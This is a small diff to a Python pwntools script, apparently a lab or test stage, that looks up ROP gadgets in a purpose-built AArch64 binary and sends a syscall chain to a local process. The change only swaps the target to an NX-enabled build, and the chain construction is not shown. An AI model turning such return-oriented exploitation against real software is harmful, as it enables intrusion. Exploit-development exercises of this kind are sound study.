@@ -20,7 +20,7 @@ def main() -> bool:
       gadget_set_x8  (ldp x8, x30, [sp], #16 ; ret)
       gadget_syscall (svc #0 ; ret)
     """
-    elf = ELF(binary("hello_aarch64"), checksec=False)
+    elf = ELF(binary("hello_aarch64_nx"), checksec=False)
     gx0, gx1, gx2, gx8, gsvc = (elf.symbols[n] for n in
                                 ("gadget_set_x0", "gadget_set_x1", "gadget_set_x2",
                                  "gadget_set_x8", "gadget_syscall"))
@@ -36,7 +36,7 @@ def main() -> bool:
         return False
     log.info(f"chain = {len(chain)} バイト / ガジェット {gx0:#x} {gx1:#x} {gx2:#x} {gx8:#x} {gsvc:#x}")
 
-    out, _rc = send_and_collect(process(binary("hello_aarch64")), chain, timeout=5.0)
+    out, _rc = send_and_collect(process(binary("hello_aarch64_nx")), chain, timeout=5.0)
     print(out[-OUT_TAIL:])
     return stage_marker(11) in out
 
